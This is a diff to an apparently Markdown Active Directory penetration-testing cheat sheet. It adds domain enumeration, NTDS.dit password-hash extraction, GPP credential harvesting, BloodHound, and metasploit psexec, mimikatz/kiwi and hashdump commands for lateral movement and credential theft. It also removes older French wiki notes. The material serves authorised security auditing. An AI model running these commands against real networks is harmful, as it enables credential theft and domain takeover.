@@ -23,7 +23,13 @@ Also, consider a machine with ports 88 and/or 139 opened to probably be a domain
 
 ### Test for anonymous access
 ```
-$ rpcclient -U "%" (-W <DOMAINANME>) <IP>
+$ rpcclient -U "%" (-W <DOMAIN_NAME>) <IP>
+```
+
+### Dump domain information
+#### Using RPC
+```
+$ rpcclient -U <USERNAME>%<PASSWORD> (-W <DOMAIN_NAME>) <IP>
 > enumdomusers                 // list user accounts
 > enumdomgroups                // list groups
 > queryusergroups <USERRID>    // get user's groups
@@ -34,12 +40,17 @@ $ rpcclient -U "%" (-W <DOMAINANME>) <IP>
 > querygroup <GROUPRID>        // get groupinfo
 > getdompwinfo                 // get domaine password policy
 ```
-### Dump domain information
+
 #### Using LDAP
 The tool ldapdomaindump permits to extract all the useful information in csv, html and json formats:
 ```
 python2 ldapdomaindump.py -u <domain>\\<user> -p <passwd> ldap://<ip_DC>:389
 ```
+`PingCastle` is a great tool to dump the domain configuration and spot vulnerabilities. It needs to be run from a Windows system:
+```
+pingcastle.exe --healthcheck --server <DOMAIN_CONTROLLER_IP> --user <USERNAME> --password <PASSWORD> --advanced-live --nullsession
+```
+
 #### Using NTDS.dit
 NTDS.dit is a file designed to domain controller replication. It contains all the internal configuration and can be parsed.  
 To create this file you need an administrator/SYSTEM access to domaine controller and a powershell:
@@ -51,9 +62,26 @@ ifm: create full c:\pentest
 ifm: quit
 ntdsutil: quit
 ``` 
+Then create table from this file:
+```
+esedbexport -m tables <PATH_TO_NTDS.dit>
+python dsusers.py ~/ntds.export/datatable.3  ~/ntds.export/link_table.4 ~/TEMP  --passwordhashes --passwordhistory --lmoutfile LM.out --ntoutfile NT.out --pwdformat john --syshive ~/SYSTEM
+```
+The tool `BTA` is specifically designed to audit the informations inside the NTDS.dit file:
+```
+sudo service mongodb start
+btaimport -t ReST -C ::mabase <PATH_TO_NTDS.dit>
+```
 
 ### Test for permissive ACL on named pipes
 https://hackinparis.com/data/slides/2017/2017_Cohen_Gil_The_forgotten_interface_Windows_named_pipes.pdf
+
+### Test for credentials in SYSVOL
+You can use `metasploit` to automatically parse the SYSVOL for credentials in the GPO:
+```
+msf > use post/windows/gather/credentials/gpp
+```
+More information at: https://adsecurity.org/?p=2288
 
 ### Test for SMB signing
 Two possible dedicated tools are:
@@ -86,7 +114,11 @@ An empty hash looks (LM and NTLM) like:
 Administrator:500:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
 ```
 
-## Loot and pivoting  
+## Loot and pivoting
+### Localize weak point in the configuration
+The tool `bloodhound` allows to quickly discover weak point in the active directory infrastructure. Given the domain configuration with the active session, it can find the hosts where interesting users are currently logged (like service account). By compromising these hosts (using known vulnerability, local admin access or privilege escalation), it can be possible to extract passwords of privileged users and get, at the end, a domain admin right.  
+Domain configuration can be extracted in the good format using `https://github.com/fox-it/BloodHound.py`.
+  
 ### RID cycling attack
 Without the actual name of the users, you can try bruteforce based on RID guessing (https://github.com/trustedsec/ridenum)  
 ```
@@ -123,12 +155,24 @@ Localize host where the credentials are valid:
 crackmapexec -u <USERNAME> -p <PASSWORD> --shares <IP_RANGE>     
 crackmapexec -u <USERNAME> -H <(NT)LM_HASH> --shares <IP_RANGE>  // for pass-the-hash technique
 ```
-
+Connect to the remote targets. One useful way is `metasploit psexec` which allow `meterpreter` usage:
+```
+msf > use exploit/windows/smb/psexec
+msf exploit(windows/smb/psexec) > set RHOST <IP>
+msf exploit(windows/smb/psexec) > set SMBDomain <DOMAIN_NAME>
+msf exploit(windows/smb/psexec) > set SMBUser <USERNAME>
+msf exploit(windows/smb/psexec) > set SMBPass <PASS>
+msf exploit(windows/smb/psexec) > run
+```
 From a remote admin access, quick win are:
 * extract other passwords from the LSASS process using `mimikatz`  
-`crackmapexec -u <USERNAME> -p <PASSWORD> <IP_RANGE> -M mimikatz`
+```
+crackmapexec -u <USERNAME> -p <PASSWORD> <IP_RANGE> -M mimikatz  // for distributed pwn  
+meterpreter> load kiwi                                           // from a meterpreter session
+meterpreter> creds_all
+```
 * extract saved passwords using `laZagne`
-* extract local hashes with `metasploit` hashdump` or 
+* extract local hashes with `metasploit hashdump`, `metasploit smart_hashdump` or `pwdump`
 
 
 
@@ -142,93 +186,10 @@ From a remote admin access, quick win are:
 https://bitvijays.github.io/LFF-IPS-P3-Exploitation.html  
 https://pen-testing.sans.org/blog/2013/04/25/smb-relay-demystified-and-ntlmv2-pwnage-with-python  
 https://byt3bl33d3r.github.io/practical-guide-to-ntlm-relaying-in-2017-aka-getting-a-foothold-in-under-5-minutes.html  
+https://github.com/DanMcInerney/icebreaker/blob/master/README.md  
 
 
 
 
-
-   
-=== 4.3) Connection au DC, récupération de la base sam : ===
-  * logger la session metasploit pour avoir les sortie quelques part : <code>metasploit> spool $fichier_log</code>
-  * utiliser psexec puis samdump 
-  * casser les hash :
-<code>
-//hash LM (première partie du hash non vide : différente de aad3b435b51404eeaad3b435b51404ee)
-
-</code>
-
-   
-
-
-==== 5) Récup d'info pour rapport : ====
-  * Utiliser Ping Castle 
-<code>
-// depuis une vm windows connecté au réseau 
-pingcastle.exe --healthcheck --server $IP_DC --user $USER --password $PASSWORD --advanced-live --nullsession
-</code>
-
-----
-
-====== EN VRAC ======
-
-==== Recup d'infos ====
-
-
-
-** Tester le SYSVOL **\\
-https://adsecurity.org/?p=2288\\
-
-
-
-** Se connecter avec un comtpe du domaine **
-<code> rpcclient -U user%password -W <domain> <ip> </code>
-
-
-
-
-
-named pipe:
-  * https://hackinparis.com/data/slides/2017/2017_Cohen_Gil_The_forgotten_interface_Windows_named_pipes.pdf
-
-----
-
-====== TOOLS ======
-==== Importer ntds.dit ====
-
-</code>
-
-dump de password hash avec ntdsextract et libesedb:
-<code>
-esedbexport -m tables path/to/ntds.dit
-python dsusers.py ~/ntds.export/datatable.3  ~/ntds.export/link_table.4 ~/TEMP  --passwordhashes --passwordhistory --lmoutfile LM.out --ntoutfile NT.out --pwdformat john --syshive ~/SYSTEM
-</code>
-==== BTA ====
-[[https://bitbucket.org/iwseclabs/bta/src|Lien BTA bitbucket]]
-
-Pour l'installtion : 
-  * pip install bta
-  * mongodb (apt-get install mongodb-server)
-  * python headers (apt-get install python-dev)
-  * libesedb ([[https://pypi.python.org/pypi/libesedb-python/20170121|libesedb 2017]]):
-<code>
-./configure --enable-python
-make
-sudo make install
-sudo ldconfig
-</code>
-
-Utilisation :
-<code>
-sudo service mongodb start
-btaimport -t ReST -C ::mabase /lien/vers/ntds.dit -h
-btaimport -t ReST -C ::mabase /lien/vers/ntds.dit info
-btaimport -t ReST -C ::mabase /lien/vers/ntds.dit CheckUAC accountDisable
-</code>
-
-==== PingCastle ====
-
-==== Icebreaker ====
-
-https://github.com/DanMcInerney/icebreaker/blob/master/README.md
 
 
